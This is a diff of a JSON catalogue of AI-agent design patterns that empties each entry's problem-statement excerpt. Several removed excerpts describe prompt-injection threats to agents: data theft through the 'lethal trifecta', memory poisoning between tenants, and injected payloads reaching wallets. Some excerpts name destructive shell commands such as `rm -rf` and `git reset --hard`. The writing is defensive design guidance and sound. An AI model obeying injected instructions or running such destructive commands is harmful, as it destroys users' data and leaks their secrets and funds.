-    "excerpt": "\n## Problem\nAn unattended run has nobody to ask. Batch jobs, evaluations, and background agents start, work, and end without a person.\n\nWhen a part of the task or of the environment is broken, the agent has no way to say so. Anthropic names three examples: a missing file, a credential that does not work, and a tool that fails without an error. The agent can then retry the same call and spend the run on it. It can work around the problem and return a result that looks complete. Or it can stop with a failure that does not name the cause.\n\nThe harness sees an exit code and a transcript. A check that counts failures cannot catch a tool that fails without an error, because there is no error to count. [Denial Tracking & Permission Escalation](denial-tracking-permission-escalation.md) and [Agent Circuit Breaker](agent-circuit-breaker.md) detect a blocker from the outside, through denials and failure rates. The report tool adds a signal from the inside."
+    "excerpt": ""
   },
   {
     "title": "Hook-Based Safety Guard Rails for Autonomous Code Agents",
@@ -3815,7 +3850,7 @@
     "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-10",
     "review_verdict": "scoped",
-    "excerpt": "\n## Problem\nAutonomous code agents running unattended can execute destructive commands (`rm -rf`, `git reset --hard`), exhaust their context window without saving state, leak secrets via `git push`, or silently produce syntax errors that cascade into later failures.\n\nThese failures share a pattern: the agent took an action that a simple automated check would have caught. The agent itself can't reliably self-police because it operates within the same context that produces the mistakes."
+    "excerpt": ""
   },
   {
     "title": "Human-in-the-Loop Approval Framework",
@@ -3859,7 +3894,7 @@
     "updated_at": "2026-12-12",
     "last_reviewed": "2026-12-11",
     "review_verdict": "changed",
-    "excerpt": "\n## Problem\nAutonomous AI agents need to execute high-risk or irreversible operations (database modifications, production deployments, system configurations, API calls) but allowing unsupervised execution creates unacceptable safety and compliance risks. Blocking all such operations defeats the purpose of agent automation."
+    "excerpt": ""
   },
   {
     "title": "Hybrid GUI & Visual Grounding",
@@ -3911,7 +3946,7 @@
     "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-12",
     "review_verdict": "contested",
-    "excerpt": "\n## Problem\nAn agent that operates a graphical interface must turn a target, such as \"the Submit button\", into an input event at the correct position. Two pure ways to do this exist, and each one fails on its own.\n\n- **Structured observation only** (DOM or accessibility tree). The agent is blind to what the tree does not expose: a canvas or WebGL surface, icon buttons with no label, custom-drawn menus, and native desktop apps with incomplete trees. It also sees nodes that the user cannot reach, such as a valid button under a cookie banner. The raw tree is large. OSWorld reports that the original XML of an accessibility tree \"contains millions of tokens\".\n- **Pixels only** (screenshot to coordinates). The model must write exact coordinates, which it does badly. The Set-of-Mark paper notes that GPT-4V \"can hardly produce a sequence of accurate coordinates\". The coordinates also drift when the screenshot resolution differs from the coordinate space of the pointer. Each step costs image tokens, and a misclick opens something that the agent then treats as real state."
+    "excerpt": ""
   },
   {
     "title": "Hybrid LLM/Code Workflow Coordinator",
@@ -3950,7 +3985,7 @@
     "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-12",
     "review_verdict": "scoped",
-    "excerpt": "\n## Problem\nLLM-driven workflows are **non-deterministic**—even well-crafted prompts can produce unpredictable results. For some tasks (for example, adding emoji to Slack messages based on PR status), occasional errors are unacceptable. But LLM workflows are fast to prototype and work well for many cases. You need both: **flexibility when experimenting** and **determinism when it matters**."
+    "excerpt": ""
   },
   {
     "title": "Incident-to-Eval Synthesis",
@@ -3986,7 +4021,7 @@
     "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-12",
     "review_verdict": "confirmed",
-    "excerpt": "\n## Problem\nMany teams run agent evaluations, but the eval suite drifts away from real failures seen in production. Incidents get resolved operationally, yet the exact failure mode is rarely converted into a durable regression test. This creates repeat incidents and false confidence from stale benchmark sets."
+    "excerpt": ""
   },
   {
     "title": "Inference-Healed Code Review Reward",
@@ -4022,7 +4057,7 @@
     "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "contested",
-    "excerpt": "\n## Problem\nSimple reward functions that only check for \"all tests passed\" fail to capture nuanced code quality issues (for example, performance regressions, style violations, missing edge-case handling). A single binary signal at the end cannot guide the agent to produce maintainable, high-quality code.\n\n- Verifying **only** final correctness misses suboptimal commits (for example, a patch that removes error handling but still passes tests).\n- Reward models that produce a single scalar lack **explainability** to tell the agent which aspect of the code needs improvement."
+    "excerpt": ""
   },
   {
     "title": "Inference-Time Scaling",
@@ -4073,7 +4108,7 @@
     "updated_at": "2026-12-10",
     "last_reviewed": "2026-12-10",
     "review_verdict": "changed",
-    "excerpt": "\n## Problem\nTraditional language models are limited by their training-time capabilities. Once trained, their performance is essentially fixed, regardless of how much compute is available at inference time. This means that for particularly challenging problems, we cannot simply \"think harder\" by allocating more computational resources to find better solutions. This limitation becomes especially apparent in complex reasoning tasks where more deliberation could lead to better outcomes."
+    "excerpt": ""
   },
   {
     "title": "Initializer-Maintainer Dual Agent Architecture",
@@ -4109,7 +4144,7 @@
     "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-10",
     "review_verdict": "changed",
-    "excerpt": "\n## Problem\nLong-running agent projects face distinct failure modes at different lifecycle stages:\n\n- **Project initialization** requires comprehensive setup: environment configuration, feature specification, test infrastructure, and progress tracking systems\n- **Incremental development** requires reading prior context, selecting the next task, implementing, and verifying—repeatedly across many sessions\n- Single-agent approaches either over-engineer each session (wasting setup time) or under-invest in foundations (leading to drift and confusion)\n- Session boundaries create context loss, causing agents to restart from scratch or lose track of project state"
+    "excerpt": ""
   },
   {
     "title": "Intelligent Bash Tool Execution",
@@ -4153,7 +4188,7 @@
     "updated_at": "2026-12-12",
     "last_reviewed": "2026-12-11",
     "review_verdict": "confirmed",
-    "excerpt": "\n## Problem\nSecure, reliable command execution from agents is complex and error-prone:\n\n- **PTY requirements**: TTY-required CLIs (coding agents, terminal UIs) fail with direct exec\n- **Security concerns**: Arbitrary command execution needs approval workflows, a request for the elevated mode\n- **Background management**: Long-running processes need tracking, output aggregation, and cleanup\n\nAgents need a multi-mode execution strategy that adapts to the command's requirements while maintaining security and reliability."
+    "excerpt": ""
   },
   {
     "title": "Intent-Level Cost Attribution",
@@ -4188,7 +4223,7 @@
     "updated_at": "2026-12-15",
     "last_reviewed": "2026-12-15",
     "review_verdict": "changed",
-    "excerpt": "\n## Problem\nAgent fleets spend LLM budget continuously and opaquely. When a bill spikes or a budget cap trips, the operator can usually answer *how much* was spent but not *which work caused it*: a single daily total hides whether the spend came from a misbehaving retry loop, one user's abnormal usage, a specific intent that quietly grew, or steady baseline load across the fleet. Without attribution at the level of the work item that triggered the calls, cost control degenerates into guesswork — you can cut a budget, but you cannot cut the right thing, and you cannot tell whether a change actually reduced waste or just moved it somewhere else."
+    "excerpt": ""
   },
   {
     "title": "Inversion of Control",
@@ -4230,7 +4265,7 @@
     "updated_at": "2026-12-12",
     "last_reviewed": "2026-12-11",
     "review_verdict": "confirmed",
-    "excerpt": "\n## Problem\nPrompt-as-puppeteer workflows force humans to micromanage each step, turning agents into expensive autocomplete tools. This limits throughput, creates brittle instructions that break on small context changes, and prevents agents from using their own planning capability."
+    "excerpt": ""
   },
   {
     "title": "Isolated VM per RL Rollout",
@@ -4268,7 +4303,7 @@
     "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-14",
     "review_verdict": "confirmed",
-    "excerpt": "\n## Problem\nDuring reinforcement learning training with tool-using agents, multiple rollouts execute simultaneously and may call destructive or stateful tools. This challenge is well-established in distributed RL research—A3C (Mnih et al., 2016) and PPO (Schulman et al., 2017) both rely on parallel isolated environment instances for stable gradient estimation.\n\n- **Cross-contamination**: One rollout's actions affect another rollout's environment\n- **Destructive commands**: Agent might run `rm -rf`, corrupting shared state\n- **State leakage**: File system changes persist across rollouts, creating inconsistent training data\n- **Reward corruption**: If rollout B sees rollout A's side effects, reward signals become meaningless\n- **Debugging nightmares**: Non-deterministic failures due to race conditions\n\nCognition faced this when training Devon's file planning agent: the agent had access to a `shell` tool that could run arbitrary commands like `grep`, `find`, or even `rm`. Running 32 parallel rollouts on shared infrastructure would cause chaos."
+    "excerpt": ""
   },
   {
     "title": "Iterative Multi-Agent Brainstorming",
@@ -4306,7 +4341,7 @@
     "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "scoped",
-    "excerpt": "\n## Problem\nFor complex problems or creative ideation, a single AI agent instance might get stuck in a local optimum or fail to explore a diverse range of solutions. Generating a breadth of ideas can be challenging for a sequential, monolithic process."
+    "excerpt": ""
   },
   {
     "title": "Iterative Prompt & Skill Refinement",
@@ -4346,7 +4381,7 @@
     "updated_at": "2026-12-12",
     "last_reviewed": "2026-12-12",
     "review_verdict": "scoped",
-    "excerpt": "\n## Problem\nAgent usage reveals gaps in prompts, skills, and tools—but how do you systematically improve them? When a workflow fails or behaves sub-optimally, you need multiple mechanisms to capture feedback and iterate. Single approaches aren't enough; you need a **multi-pronged refinement strategy**."
+    "excerpt": ""
   },
   {
     "title": "Judge-Gated Finding Exchange Between Parallel Sub-Agents",
@@ -4397,7 +4432,7 @@
     "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-12",
     "review_verdict": "changed",
-    "excerpt": "\n## Problem\nSay you hand one bug to three sub-agents with three different angles: one reads the CI config, one tries to reproduce it locally, one goes through recent commits. When the reports come back, you find the second one spent half its run fighting something the first had already figured out.\n\nSeparate context windows are the reason parallel sub-agents are worth having. Each one thinks about its own slice without wading through the others' output. They are also the reason this keeps happening: nothing one of them learns reaches the others until the parent reads the final reports, and by then it is too late to help.\n\nThe obvious fixes each break something else. Report only to the parent, and findings arrive after the run. Put everyone in one shared chat, and every context fills up with other people's progress updates. Let each sub-agent's own model decide what to tell whom, and every such decision costs a full turn, which a busy model mostly skips anyway. Forward anything tagged \"finding\" by rule, and the rule cannot tell a fact one sibling badly needs from a status update nobody does.\n\nA shared board has a quieter problem too: notes stay up after they stop being true. One sub-agent posts \"the test suite can't run in this sandbox\". A few minutes later it notices an inherited environment variable, unsets it, and the tests run fine. Everyone who read the first note is still working around it."
+    "excerpt": ""
   },
   {
     "title": "Lane-Based Execution Queueing",
@@ -4433,7 +4468,7 @@
     "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "changed",
-    "excerpt": "\n## Problem\nTraditional agent systems serialize all operations through a single execution queue, creating bottlenecks that limit throughput. Concurrent execution is desirable but risky:\n\n- **Interleaving hazards**: Multiple commands writing to stdin/stdout simultaneously corrupt user-facing output\n- **Race conditions**: Shared state access without proper synchronization causes data corruption\n- **Deadlock risks**: Naive concurrent queuing can create circular dependencies between operations\n\nAgentic systems need parallelism to remain responsive (for example, background tasks shouldn't block user interactions), but must preserve isolation guarantees."
+    "excerpt": ""
   },
   {
     "title": "Language Agent Tree Search (LATS)",
@@ -4473,7 +4508,7 @@
     "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-12",
     "review_verdict": "scoped",
-    "excerpt": "\n## Problem\nCurrent language agents often struggle with complex reasoning tasks that require exploration of multiple solution paths. Simple linear approaches like ReACT or basic reflection patterns can get stuck in local optima or fail to consider alternative strategies. This is particularly problematic for tasks requiring strategic planning, mathematical reasoning, or multi-step problem solving where early decisions significantly impact later outcomes."
+    "excerpt": ""
   },
   {
     "title": "Layered Configuration Context",
@@ -4516,7 +4551,7 @@
     "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-11",
     "review_verdict": "scoped",
-    "excerpt": "\n## Problem\nAI agents require relevant context to perform effectively. Providing this context manually in every prompt is cumbersome, and a one-size-fits-all global context is often too broad or too narrow. Different projects, users, and organizational policies may require different baseline information for the agent."
+    "excerpt": ""
   },
   {
     "title": "Lethal Trifecta Threat Model",
@@ -4557,7 +4592,7 @@
     "updated_at": "2026-12-12",
     "last_reviewed": "2026-12-10",
     "review_verdict": "confirmed",
-    "excerpt": "\n## Problem\nCombining three agent capabilities—\n1. **Access to private data**\n2. **Exposure to untrusted content**\n3. **Ability to externally communicate**\n\n—creates a straightforward path for prompt-injection attackers to steal sensitive information.  \nLLMs cannot reliably distinguish \"good\" instructions from malicious ones once they appear in the same context window."
+    "excerpt": ""
   },
   {
     "title": "LLM Map-Reduce Pattern",
@@ -4593,7 +4628,7 @@
     "updated_at": "2026-12-15",
     "last_reviewed": "2026-12-15",
     "review_verdict": "scoped",
-    "excerpt": "\n## Problem\nWhen many untrusted documents are processed in a single reasoning context, one malicious item can influence global conclusions. This creates cross-document contamination where a single poisoned input affects unrelated items and final decisions."
+    "excerpt": ""
   },
   {
     "title": "LLM Observability",
@@ -4640,7 +4675,7 @@
     "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-11",
     "review_verdict": "confirmed",
-    "excerpt": "\n## Problem\nAgents introduce **non-determinism**—the same input can produce different outputs. When agents do something sub-optimal, users flag it as a \"bug\" even if it's just prompt ambiguity. Debugging these issues requires tracing through complex multi-step workflows, but standard logging (CloudWatch, Lambda logs) is painful to navigate. Engineers need easy access to workflow execution details to debug quickly, or agents won't get adopted."
+    "excerpt": ""
   },
   {
     "title": "LLM-Friendly API Design",
@@ -4676,7 +4711,7 @@
     "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "contested",
-    "excerpt": "\n## Problem\nFor AI agents to reliably and effectively use tools, especially APIs or internal libraries, the design of these interfaces matters. APIs designed solely for human consumption might be ambiguous or overly complex for an LLM to use correctly without extensive fine-tuning or elaborate prompting."
+    "excerpt": ""
   },
   {
     "title": "Local-First Credential Broker",
@@ -4717,7 +4752,7 @@
     "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-12",
     "review_verdict": "scoped",
-    "excerpt": "\n## Problem\nAI agents increasingly need to call authenticated third-party APIs: post a Slack message, create a Linear issue, charge a Stripe customer, write to a GitHub repo. The dominant pattern today is to hand the agent raw credentials through environment variables, `.env` files, or per-tool config blocks. That breaks in several ways:\n\n- **Token leakage through context.** Agents that read environment variables can echo them into logs, prompts, error traces, or shared conversation transcripts. One careless `os.environ` printout in a tool call is enough to leak a long-lived API key.\n- **No OAuth refresh.** Static API keys never expire and can be reused indefinitely if exposed; OAuth access tokens need refresh logic the agent shouldn't be writing per-provider.\n- **Per-tool drift.** Every CLI, every framework, every skill builds its own credential bootstrap. The result is the same secret in `~/.config/foo/`, `~/.bar/credentials`, `.env`, and shell history.\n- **Hosted credential services trade one problem for another.** Routing credentials through a SaaS broker fixes the leakage problem but requires sending OAuth refresh tokens to a third party, creates a new audit surface, and adds a network dependency at runtime.\n\nThe pattern below keeps credentials local to the user's machine while still keeping them out of the agent's process."
+    "excerpt": ""
   },
   {
     "title": "Markdown Polis — Multi-Vendor Agent Coordination via Filesystem Constitution",
@@ -4771,7 +4806,7 @@
     "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "contested",
-    "excerpt": "\n## Problem\nWhen agents from different vendors (Claude Code, Codex, Gemini CLI, Cursor, local Ollama, and so on) work on the same long-lived project, they have no native channel for \"who's good at what,\" \"what did we already try,\" or \"what does this team consider done.\" Each session starts cold. Hardcoded handoff prompts grow stale. The cheap-but-fragile alternative — declarative `AGENTS.md` rules — captures intent but never learns from outcomes. That alternative got stronger while this pattern was idle: [AGENTS.md](https://agents.md) is now a vendor-neutral instruction-file standard stewarded by the Agentic AI Foundation under the Linux Foundation and read by more than twenty coding agents and tools, so bridge files are a reliable entry point even though they still do not learn."
+    "excerpt": ""
   },
   {
     "title": "MCP Pattern Server for Coding Assistants",
@@ -4809,7 +4844,7 @@
     "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-12",
     "review_verdict": "scoped",
-    "excerpt": "\n## Problem\nAI coding assistants lack domain-specific knowledge about framework best practices. When building LangGraph agents, developers must repeatedly explain patterns, copy-paste from docs, or watch the AI reinvent suboptimal solutions. The assistant's training data is often outdated relative to fast-moving frameworks."
+    "excerpt": ""
   },
   {
     "title": "Memory Consolidation, Decay & Contradiction Resolution",
@@ -4862,7 +4897,7 @@
     "updated_at": "2026-12-14",
     "last_reviewed": "2026-12-14",
     "review_verdict": "contested",
-    "excerpt": "\n## Problem\nMost agent memory is append-only. Each turn is embedded and appended, and nothing revises what is already stored. The store then collects three kinds of waste:\n\n- **Superseded facts.** The user lived in Berlin last year and lives in London now. Both statements stay, and the query \"Where does the user live?\" matches both.\n- **Near-copies.** Each new phrasing of one preference is stored again, so the top-k window fills with copies of one fact.\n- **Spent episodes.** \"The import ran on Tuesday\" matters for one day and is noise afterwards.\n\nSimilarity ranks by relevance to the query and not by truth. Retrieval returns the old fact together with the new fact, and the agent cannot tell which one is current. [Zep](https://arxiv.org/abs/2501.13956) names the cause: retrieval methods for agents \"are limited to static document retrieval\", while conversations and business data change without stop. The [Mem0 paper](https://arxiv.org/abs/2504.19413) shows the symptom in one baseline: the OpenAI baseline, with memories that ChatGPT extracted, scored below 15% on temporal questions, \"primarily due to missing timestamps in most generated memories\".\n\n[Episodic Memory Retrieval & Injection](episodic-memory-retrieval-injection.md) names this failure and suggests a `supersedes` link. This entry specifies the mechanism behind that link."
+    "excerpt": ""
   },
   {
     "title": "Memory Reinforcement Learning (MemRL)",
@@ -4900,7 +4935,7 @@
     "updated_at": "2026-12-14",
     "last_reviewed": "2026-12-14",
     "review_verdict": "scoped",
-    "excerpt": "\n## Problem\nLLMs struggle with **runtime self-evolution** due to the stability-plasticity dilemma:\n\n- **Fine-tuning**: Computationally expensive and prone to catastrophic forgetting\n- **RAG/memory systems**: Rely on semantic similarity that retrieves noise\n- **No utility learning**: Can't distinguish high-value strategies from semantically similar but ineffective ones\n\nStandard retrieval assumes \"similar implies useful,\" but that's often wrong. A semantically relevant past solution might actually be a bad approach for the current task."
+    "excerpt": ""
   },
   {
     "title": "Memory Synthesis from Execution Logs",
@@ -4938,7 +4973,7 @@
     "updated_at": "2026-12-14",
     "last_reviewed": "2026-12-14",
     "review_verdict": "changed",
-    "excerpt": "\n## Problem\nIndividual task execution transcripts contain valuable learnings, but:\n\n- **Too specific**: \"Make this button pink\" isn't useful as general guidance\n- **Unknown relevance**: Hard to predict which learnings apply to future tasks\n- **Scattered knowledge**: Insights buried across hundreds of conversation logs\n- **Abstraction challenge**: Difficult to know the right level of generality\n\nSimply memorizing everything creates noise; ignoring everything loses valuable patterns."
+    "excerpt": ""
   },
   {
     "title": "Merged Code + Language Skill Model",
@@ -4974,7 +5009,7 @@
     "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-14",
     "review_verdict": "scoped",
-    "excerpt": "\n## Problem\nBuilding a **unified model** that excels both at **natural language tasks** (for example, summarization, documentation generation) and **code generation/reasoning** typically requires a massive centralized training run. This is:\n\n- **Compute-Intensive:** Training from scratch on both code and language corpora demands enormous resources.\n- **Susceptible to Interference:** When mixing code and NL tasks in one pipeline, the model may forget earlier skills."
+    "excerpt": ""
   },
   {
     "title": "Milestone Escrow for Agent Resource Funding",
@@ -5011,7 +5046,7 @@
     "updated_at": "2026-12-15",
     "last_reviewed": "2026-12-15",
     "review_verdict": "scoped",
-    "excerpt": "\n## Problem\nAutonomous agent teams can need ongoing resources (compute, API spend, tools) over many steps. Without a funding model that enforces guardrails, they either require heavy human intervention or risk budget runaway."
+    "excerpt": ""
   },
   {
     "title": "Multi-Model Orchestration for Complex Edits",
@@ -5047,7 +5082,7 @@
     "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-12",
     "review_verdict": "scoped",
-    "excerpt": "\n## Problem\nA single large language model, even if powerful, may not be optimally suited for all sub-tasks involved in a complex operation like multi-file code editing. Tasks such as understanding broad context, generating precise code, and applying edits might benefit from specialized model capabilities."
+    "excerpt": ""
   },
   {
     "title": "Multi-Platform Communication Aggregation",
@@ -5083,7 +5118,7 @@
     "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "changed",
-    "excerpt": "\n## Problem\nUsers communicate across multiple platforms (email, Slack, iMessage, and so on) and need to search for information that might exist in any of them. Searching each platform manually is slow and error-prone. An agent tasked with \"find what X said about Y\" must know which platform to check—or check all of them."
+    "excerpt": ""
   },
   {
     "title": "Multi-Platform Webhook Triggers",
@@ -5122,7 +5157,7 @@
     "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "changed",
-    "excerpt": "\n## Problem\nAn internal agent only provides value when its workflows are initiated. Building out a library of workflow initialization mechanisms (triggers) is core to agent adoption. Without easy triggers, employees can't effectively automate their day-to-day workflows."
+    "excerpt": ""
   },
   {
     "title": "Multi-Tenant Agent & Memory Isolation",
@@ -5176,7 +5211,7 @@
     "updated_at": "2026-12-12",
     "last_reviewed": "2026-12-11",
     "review_verdict": "confirmed",
-    "excerpt": "\n## Problem\nOne agent deployment often serves many customers. Each customer must see only its own data. The content of one customer must not steer the agent for another.\n\nMost teams isolate the compute: one sandbox for each session. An agent keeps state in more places than a usual service, and each one can leak.\n\n- **Execution:** `/tmp`, mounted volumes, environment variables, and the memory of a warm process.\n- **Retrieval and memory:** vector indexes, conversation stores, and episodic memory that the agent reads and writes.\n- **Caches:** semantic response caches, tool-result caches, and provider prompt caches.\n- **Credentials and egress:** tokens, and the destinations that the agent can reach.\n\nThe model sits in the path of each plane. The OWASP threat list calls memory poisoning possible through \"exploiting shared memory allowing users to affect other users\". A sandbox around the process does not stop a shared index or a shared cache from returning the row of another tenant."
+    "excerpt": ""
   },
   {
     "title": "Non-Custodial Spending Controls",
@@ -5214,7 +5249,7 @@
     "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-12",
     "review_verdict": "confirmed",
-    "excerpt": "\n## Problem\nAI agents that can initiate wallet actions may issue unsafe transactions under prompt drift, buggy loops, or compromised prompts. If spending approvals are handled directly inside agent prompts or application logic, safety constraints are easy to bypass. The risk compounds when one agent has wallet access, reads untrusted content, and can make outbound network calls: prompt-injection payloads then have a direct path to funds."
+    "excerpt": ""
   },
   {
     "title": "Non-Generative Judgment Routing with Typed Escalation",
@@ -5263,7 +5298,7 @@
     "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "changed",
-    "excerpt": "\n## Problem\nAn agent loop mixes two kinds of steps that look alike in the code and are not alike at all.\n\nSome steps have to produce text: write the commit message, explain why the test failed, emit the patch, answer the user. The text *is* the deliverable.\n\nOther steps only have to produce a decision that the control flow immediately consumes: is the build finished, which of these thirty page elements is the login button, is this shell command safe to run unattended, does this message still earn its place in the context window. Nothing downstream reads prose here — the loop reads one bit, one index, or one number.\n\nSending both kinds to the same generative model charges the same price for both. The decision step pays for a full autoregressive decode and its latency, and returns a free-form string the caller must parse back into the decision it already knew the shape of. Those steps are also the ones that repeat: they fire on every iteration, so their cost compounds while each one carries a token's worth of information. And because the answer space was never declared, the model can answer outside it — hedge, explain, invent a third option — leaving the caller to re-prompt or guess."
+    "excerpt": ""
   },
   {
     "title": "One OS User per Agent",
@@ -5310,7 +5345,7 @@
     "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-12",
     "review_verdict": "confirmed",
-    "excerpt": "\n## Problem\nA fleet of *long-lived* agents is a different problem from a fleet of ephemeral task runners. The\nagents stay up for weeks, share one working tree, edit each other's files, and are expected to leave\nan audit trail a human can read months later.\n\nThe reflex is a container or a VM per agent. For this shape it fits badly:\n\n- **The shared working tree fights the boundary.** The whole point is that the agents collaborate on\n  one repo, so most of the isolation gets punched back out as bind mounts.\n- **You add a second supervisor.** The host already has one. Now there is an orchestrator on top of\n  it, with its own restart semantics and its own failure modes.\n- **Attribution needs deliberate identity mapping.** Containers can provide distinct identities,\n  but shared mounts still need consistent host uid mapping and audit records to identify writers.\n  A separate host uid per persistent agent is one direct way to organize process identity.\n- **Per-agent privilege has nowhere to live.** Giving one agent the ability to restart a service, and\n  denying it to the others, becomes bespoke policy rather than a line in `sudoers`.\n\nMeanwhile the host already ships an identity primitive that supports these requirements, and is older than every\nagent framework on it."
+    "excerpt": ""
   },
   {
     "title": "Opponent Processor / Multi-Agent Debate Pattern",
@@ -5348,7 +5383,7 @@
     "updated_at": "2026-12-14",
     "last_reviewed": "2026-12-12",
     "review_verdict": "scoped",
-    "excerpt": "\n## Problem\nSingle-agent decision making can suffer from:\n\n- **Confirmation bias**: Agent finds evidence supporting initial hypothesis\n- **Limited perspectives**: One context window misses alternative approaches\n- **Insufficient scrutiny**: No adversarial pressure to defend decisions\n- **Unexamined assumptions**: Agent doesn't challenge its own reasoning"
+    "excerpt": ""
   },
   {
     "title": "Oracle and Worker Multi-Model Approach",
@@ -5383,7 +5418,7 @@
     "updated_at": "2026-12-14",
     "last_reviewed": "2026-12-12",
     "review_verdict": "changed",
-    "excerpt": "\n## Problem\nRelying on a single AI model creates a trade-off between capability and cost. High-performance models are expensive for routine tasks, while cost-effective models may lack the reasoning power for complex problems."
+    "excerpt": ""
   },
   {
     "title": "Orchestration Prompt-Writing Benchmark",
@@ -5436,7 +5471,7 @@
     "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "scoped",
-    "excerpt": "\n## Problem\nMulti-agent systems depend on an orchestrator correctly splitting a task's information among sub-agent roles: which fragment goes to which role, what each sub-agent is and is not told, and how that translates into the literal prompt text each sub-agent receives. End-to-end evals (execution success, tool-call correctness) and topology definitions (who talks to whom) both assume this hand-off step is done correctly, but neither tests it directly. A sub-agent can still stumble through a task with an incomplete or wrongly-scoped prompt, masking an orchestration bug until the system is scaled to harder tasks or unfamiliar topologies, where mis-assigned information becomes the dominant failure mode."
+    "excerpt": ""
   },
   {
     "title": "Out-of-Process Provider-Boundary Replay",
@@ -5494,7 +5529,7 @@
     "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "confirmed",
-    "excerpt": "\n## Problem\nAn agent session is expensive to reproduce. Re-running it costs tokens, needs the network, and the\nmodel may not make the same choices twice — so \"what did it actually do, and why\" usually gets\nanswered from logs rather than from the run itself.\n\nThe usual fix is to instrument the framework: a callback handler, a tracing decorator, a monkey\npatch around the client. That works until it doesn't:\n\n- **It is per-framework.** Every agent library needs its own hook, and the hooks move between\n  releases faster than the integrations that wrap them.\n- **It records an interpretation, not the traffic.** A handler sees the objects the framework built,\n  after the framework already normalised, retried, or merged streamed chunks.\n- **It cannot capture what you did not anticipate.** A field added by a provider last week is not in\n  your span schema, so it is not in your trace.\n- **It changes the program under test.** The run you recorded is a run with your instrumentation in\n  it."
+    "excerpt": ""
   },
   {
     "title": "Output Verification Loop",
@@ -5537,7 +5572,7 @@
     "updated_at": "2026-12-14",
     "last_reviewed": "2026-12-14",
     "review_verdict": "changed",
-    "excerpt": "\n## Problem\nLLM agents confidently produce outputs that contain factual errors, hallucinated citations, or unsupported claims. In multi-agent pipelines the problem compounds: one agent's hallucination becomes another agent's input. Standard reflection loops catch stylistic issues but lack grounding against external evidence, so factual errors pass through unchallenged."
+    "excerpt": ""
   },
   {
     "title": "Own-Check Fault Injection",
@@ -5591,7 +5626,7 @@
     "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "confirmed",
-    "excerpt": "\n## Problem\nMulti-agent pipelines increasingly gate real work behind their own quality machinery:\nreviewer agents, deterministic guardrail callbacks, escalation interrupts, orchestrator\nprogress ledgers. That machinery underwrites a widespread operational assumption — *if\nsomething goes wrong mid-pipeline, some check will catch it.*\n\nThe assumption is rarely tested, because the usual evidence for it is the wrong\nmeasurement. End-to-end pass rate tells you the pipeline produced a good answer. It does\nnot tell you whether anything would have noticed a bad input. Those come apart badly: a\npipeline can absorb a corrupted tool result, silently route around it, and still emit a\ncorrect answer. Every dashboard stays green, and you have learned nothing about the case\nyour pipeline *cannot* absorb.\n\nWorse, capability benchmarks and external monitors both miss the question. A benchmark\nasks whether the agent is smart. An external monitor asks whether *you* can detect a\nproblem from outside. Neither asks whether the self-verification you already paid for\nactually fires."
+    "excerpt": ""
   },
   {
     "title": "Parallel Tool Call Learning",
@@ -5628,7 +5663,7 @@
     "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "scoped",
-    "excerpt": "\n## Problem\nAgents often execute tool calls sequentially even when they could run in parallel:\n\n- **Unnecessary latency**: Sequential calls add up when tool execution time dominates inference time\n- **Inefficient exploration**: Agent waits for one result before deciding the next action\n- **Poor tool utilization**: Multiple independent information needs handled one-by-one\n- **Suboptimal learned behavior**: Some base models, such as Mistral 7B, may not naturally parallelize without training signal\n\nCognition observed this with Devon: the baseline model would make 8-10 sequential tool calls during file planning, taking significant time even though many calls could have run in parallel."
+    "excerpt": ""
   },
   {
     "title": "Persistent Test Memory Feedback Loop",
@@ -5686,7 +5721,7 @@
     "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-12",
     "review_verdict": "contested",
-    "excerpt": "\n## Problem\nAn agent that executes end-to-end tests without durable memory starts each run from\nscratch. It repeatedly rediscovers navigation paths, semantic landmarks, and known\nfailure causes. When an interface changes, brittle replay can fail even though the\nuser intent is unchanged.\n\nSaving every trace is not enough. Raw traces contain transient state, sensitive\nvalues, and accidental successes. Replaying them uncritically turns old evidence\ninto a new source of test flakiness."
+    "excerpt": ""
   },
   {
     "title": "PII Tokenization",
@@ -5728,7 +5763,7 @@
     "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-10",
     "review_verdict": "scoped",
-    "excerpt": "\n## Problem\nAI agents often need to process workflows involving personally identifiable information (PII) such as emails, phone numbers, addresses, or financial data. However, sending raw PII through the model's context creates privacy risks and compliance concerns. Organizations need agents to orchestrate data workflows without exposing sensitive information to the LLM."
+    "excerpt": ""
   },
   {
     "title": "Plan-Then-Execute Pattern",
@@ -5770,7 +5805,7 @@
     "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-10",
     "review_verdict": "scoped",
-    "excerpt": "\n## Problem\nWhen planning and execution are interleaved in one loop, untrusted tool outputs can influence which action is selected next. That makes the control flow itself attackable: a malicious intermediate result can redirect the agent into unsafe tools or unauthorized operations."
+    "excerpt": ""
   },
   {
     "title": "Planner-Worker Separation for Long-Running Agents",
@@ -5806,7 +5841,7 @@
     "updated_at": "2026-12-16",
